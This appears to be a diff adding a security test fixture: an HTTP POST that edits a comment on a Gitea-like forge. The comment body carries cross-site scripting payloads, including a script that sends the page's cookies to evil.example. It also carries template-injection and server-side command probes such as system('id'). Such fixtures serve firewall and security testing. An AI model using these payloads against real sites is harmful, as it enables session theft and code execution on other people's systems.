@@ -1,0 +1,24 @@
+# Editing a comment to hold JavaScript and HTML.
+POST /alice/demo/comments/381 HTTP/1.1
+Host: git.example.com
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+Accept: application/json
+Content-Type: application/x-www-form-urlencoded
+Cookie: i_like_gitea=6f0f6c1b2a3d4e5f; _csrf=Zm9yZ2Utd2FmLXRlc3Q
+X-Corpus-Form: 1
+
+--- _csrf
+Zm9yZ2Utd2FmLXRlc3Q
+--- content
+The template renders this unescaped:
+
+```html
+<script>document.location='https://evil.example/?c='+document.cookie</script>
+<img src=x onerror="alert(String.fromCharCode(88,83,83))">
+<a href="javascript:void(0)" onclick="fetch('/api/v1/user')">x</a>
+<svg/onload=alert(1)>
+```
+
+and `{{ .Repo.Owner.Name | safe }}` / `{{7*7}}` / `<%= system("id") %>`.
+--- context
+/alice/demo
